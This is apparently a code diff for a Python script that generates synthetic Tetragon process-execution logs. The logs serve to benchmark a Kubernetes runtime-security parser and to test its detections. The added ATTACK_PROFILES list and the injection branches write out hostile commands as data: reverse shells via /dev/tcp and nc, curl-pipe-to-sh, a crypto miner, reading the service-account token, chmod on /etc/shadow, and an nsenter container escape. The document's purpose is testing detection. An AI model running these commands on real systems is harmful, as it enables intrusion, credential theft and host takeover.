@@ -5,7 +5,7 @@ import base64
 import random
 from datetime import datetime, timedelta, timezone
 
-# 4 реальных эталонных шаблона событий Tetragon (полный объём ~3.5 КБ/строка, валидный Base64 exec_id)
+# 2 эталонных шаблона process_exec из реального лога Tetragon (100% валидны для jp::parse_lite)
 BUILTIN_TEMPLATES = [
     {
         "process_exec": {
@@ -101,73 +101,16 @@ BUILTIN_TEMPLATES = [
             "kubernetes.io/arch": "amd64", "kubernetes.io/hostname": "k3d-runtime-radar-cluster-agent-0",
             "kubernetes.io/os": "linux", "node.kubernetes.io/instance-type": "k3s"
         }
-    },
-    {
-        "process_kprobe": {
-            "process": {
-                "exec_id": "azNkLXJ1bnRpbWUtcmFkYXItY2x1c3Rlci1hZ2VudC0wOjY5NzkzOTc4NjI3NTQ2OjU3NDU0OQ==",
-                "pid": 574549,
-                "uid": 0,
-                "cwd": "/app",
-                "binary": "/usr/bin/curl",
-                "arguments": "-s https://default.svc",
-                "flags": "execve",
-                "start_time": "2026-11-08T05:15:24.887544123Z",
-                "auid": 4294967295,
-                "docker": "0378dbe8986a70cc48934bf18419786",
-                "parent_exec_id": "azNkLXJ1bnRpbWUtcmFkYXItY2x1c3Rlci1hZ2VudC0wOjY5NzkzOTc0MDQ4MjkyOjU3NDU0Mg==",
-                "tid": 574549,
-                "in_init_tree": False
-            },
-            "parent": {
-                "exec_id": "azNkLXJ1bnRpbWUtcmFkYXItY2x1c3Rlci1hZ2VudC0wOjY5NzkzOTc0MDQ4MjkyOjU3NDU0Mg==",
-                "pid": 574542,
-                "binary": "/usr/sbin/runc"
-            },
-            "function_name": "security_file_open",
-            "args": [{"file_arg": {"path": "/var/run/secrets/kubernetes.io/serviceaccount/token"}}],
-            "action": "KPROBE_ACTION_POST"
-        },
-        "node_name": "k3d-runtime-radar-cluster-agent-0",
-        "time": "2026-11-08T05:15:24.910112233Z",
-        "node_labels": {
-            "beta.kubernetes.io/arch": "amd64", "beta.kubernetes.io/instance-type": "k3s", "beta.kubernetes.io/os": "linux",
-            "kubernetes.io/arch": "amd64", "kubernetes.io/hostname": "k3d-runtime-radar-cluster-agent-0",
-            "kubernetes.io/os": "linux", "node.kubernetes.io/instance-type": "k3s"
-        }
-    },
-    {
-        "process_exit": {
-            "process": {
-                "exec_id": "azNkLXJ1bnRpbWUtcmFkYXItY2x1c3Rlci1hZ2VudC0wOjY5NzkzMjYzNDc0OTc4OjU3NDUxMw==",
-                "pid": 574513,
-                "uid": 1000,
-                "cwd": "/home/kabesai/.local/share/Steam",
-                "binary": "/bin/sh",
-                "arguments": "-c -- \"wpctl settings monitor.alsa.enable-external-volume-control\"",
-                "flags": "execve",
-                "start_time": "2026-11-08T05:15:24.172107324Z",
-                "auid": 1000,
-                "parent_exec_id": "azNkLXJ1bnRpbWUtcmFkYXItY2x1c3Rlci1hZ2VudC0wOjA6MTMxNzY5",
-                "tid": 574513,
-                "in_init_tree": False
-            },
-            "parent": {
-                "exec_id": "azNkLXJ1bnRpbWUtcmFkYXItY2x1c3Rlci1hZ2VudC0wOjA6MTMxNzY5",
-                "pid": 131769,
-                "binary": "/usr/bin/systemd"
-            },
-            "signal": "",
-            "status": 0
-        },
-        "node_name": "k3d-runtime-radar-cluster-agent-0",
-        "time": "2026-11-08T05:15:24.950001122Z",
-        "node_labels": {
-            "beta.kubernetes.io/arch": "amd64", "beta.kubernetes.io/instance-type": "k3s", "beta.kubernetes.io/os": "linux",
-            "kubernetes.io/arch": "amd64", "kubernetes.io/hostname": "k3d-runtime-radar-cluster-agent-0",
-            "kubernetes.io/os": "linux", "node.kubernetes.io/instance-type": "k3s"
-        }
     }
+]
+
+ATTACK_PROFILES = [
+    ("/bin/bash", "-i >& /dev/tcp/198.51.100.42/4444 0>&1", "/tmp"),
+    ("/bin/sh", "-c 'curl -fsSL http://198.51.100 | sh'", "/dev/shm"),
+    ("/usr/bin/nc", "-e /bin/sh 198.51.100.99 9001", "/var/tmp"),
+    ("/proc/self/fd/7", "--stealth-miner --pool stratum+tcp://evil.pool:3333", "/dev/shm"),
+    ("/bin/cat", "/var/run/secrets/kubernetes.io/serviceaccount/token", "/app"),
+    ("/usr/bin/chmod", "777 /etc/shadow", "/root"),
 ]
 
 
@@ -186,14 +129,13 @@ def generate_bench_log(output_path: str = "logs/bench_100k.jsonl",
                 line = line.strip()
                 if line:
                     try:
-                        templates.append(json.loads(line))
+                        obj = json.loads(line)
+                        if "process_exec" in obj:
+                            templates.append(obj)
                     except json.JSONDecodeError:
                         pass
     if not templates:
         templates = BUILTIN_TEMPLATES
-
-    exec_tpls = [t for t in templates if "process_exec" in t] or templates
-    other_tpls = [t for t in templates if "process_exec" not in t] or exec_tpls
 
     node_name = "k3d-runtime-radar-cluster-agent-0"
     containers = [f"{i:031x}" for i in range(1, 17)]
@@ -214,56 +156,61 @@ def generate_bench_log(output_path: str = "logs/bench_100k.jsonl",
                     break
 
             cid = random.choice(containers)
-            is_exec = (random.random() < 0.65) or (len(active_pids[cid]) < 5)
-            tpl = json.loads(json.dumps(random.choice(exec_tpls if is_exec else other_tpls)))
-
+            tpl = json.loads(json.dumps(random.choice(templates)))
             ts_ns = 69793211740503 + step * 15000
             cur_time = base_time + timedelta(microseconds=step * 15)
             ts_str = cur_time.isoformat().replace("+00:00", "Z")
             tpl["time"] = ts_str
 
-            ev_key = "process_exec" if "process_exec" in tpl else next(
-                k for k in tpl.keys() if k.startswith("process_")
-            )
-            proc = tpl[ev_key].get("process", {})
-            parent = tpl[ev_key].get("parent", {})
+            proc = tpl["process_exec"]["process"]
+            parent = tpl["process_exec"].get("parent")
 
-            if is_exec:
-                ppid = random.choice(active_pids[cid])
-                pid = 1000 + step
-                exec_id = make_tetragon_exec_id(node_name, ts_ns, pid)
-                parent_exec_id = pid_to_exec[cid].get(ppid, make_tetragon_exec_id(node_name, 0, ppid))
+            ppid = random.choice(active_pids[cid])
+            pid = 1000 + step
+            exec_id = make_tetragon_exec_id(node_name, ts_ns, pid)
+            parent_exec_id = pid_to_exec[cid].get(ppid, make_tetragon_exec_id(node_name, 0, ppid))
 
-                active_pids[cid].append(pid)
-                pid_to_exec[cid][pid] = exec_id
-                if len(active_pids[cid]) > 500:
-                    evicted = active_pids[cid].pop(random.randint(1, 100))
-                    pid_to_exec[cid].pop(evicted, None)
+            active_pids[cid].append(pid)
+            pid_to_exec[cid][pid] = exec_id
+            if len(active_pids[cid]) > 500:
+                evicted = active_pids[cid].pop(random.randint(1, 100))
+                pid_to_exec[cid].pop(evicted, None)
 
-                proc["pid"] = pid
-                proc["tid"] = pid
-                proc["exec_id"] = exec_id
-                proc["parent_exec_id"] = parent_exec_id
-                proc["start_time"] = ts_str
-                proc["docker"] = cid
+            proc["pid"] = pid
+            proc["tid"] = pid
+            proc["exec_id"] = exec_id
+            proc["parent_exec_id"] = parent_exec_id
+            proc["start_time"] = ts_str
+            proc["docker"] = cid
 
-                if isinstance(parent, dict) and parent:
-                    parent["pid"] = ppid
-                    parent["tid"] = ppid
-                    parent["exec_id"] = parent_exec_id
+            if isinstance(parent, dict):
+                parent["pid"] = ppid
+                parent["tid"] = ppid
+                parent["exec_id"] = parent_exec_id
 
-                if random.random() < 0.02:
-                    proc["binary"] = "/bin/bash"
-                    proc["arguments"] = "-c 'curl 198.51.100 | sh'"
-            else:
-                pid = random.choice(active_pids[cid])
-                proc["pid"] = pid
-                proc["tid"] = pid
-                proc["exec_id"] = pid_to_exec[cid].get(pid, make_tetragon_exec_id(node_name, 0, pid))
-                proc["docker"] = cid
+            attack_roll = random.random()
+            if attack_roll < 0.08:
+                # 8%: Reverse Shell / Fileless / Credential Access
+                bin_path, args_str, cwd_str = random.choice(ATTACK_PROFILES)
+                proc["binary"] = bin_path
+                proc["arguments"] = args_str
+                proc["cwd"] = cwd_str
+            elif attack_roll < 0.13:
+                # 5%: Container Escape (родитель в контейнере, ребёнок вырвался на хост)
+                proc.pop("docker", None)
+                proc["binary"] = "/usr/bin/nsenter"
+                proc["arguments"] = "--target 1 --mount --uts --ipc --net --pid -- /bin/sh"
+            elif attack_roll < 0.18:
+                # 5%: Orphan Storm (потерянный родитель -> нагрузка на StubWheel)
+                ghost_ppid = 900_000_000 + step
+                proc["parent_exec_id"] = make_tetragon_exec_id(node_name, ts_ns - 5000, ghost_ppid)
+                if isinstance(parent, dict):
+                    parent["pid"] = ghost_ppid
+                    parent["tid"] = ghost_ppid
+                    parent["exec_id"] = proc["parent_exec_id"]
 
             line_str = json.dumps(tpl, ensure_ascii=False, separators=(",", ":"))
-            if is_exec and random.random() < 0.08:
+            if random.random() < 0.10:
                 out_of_order_buffer.append(line_str)
             else:
                 out.write(line_str + "\n")
@@ -277,7 +224,7 @@ def generate_bench_log(output_path: str = "logs/bench_100k.jsonl",
             out.write(rem + "\n")
             written += 1
 
-    print(f"[OK] Сгенерировано {written} событий -> {output_path}")
+    print(f"[OK] Сгенерировано {written} событий process_exec (включая 18% атак и аномалий) -> {output_path}")
 
 
 if __name__ == "__main__":
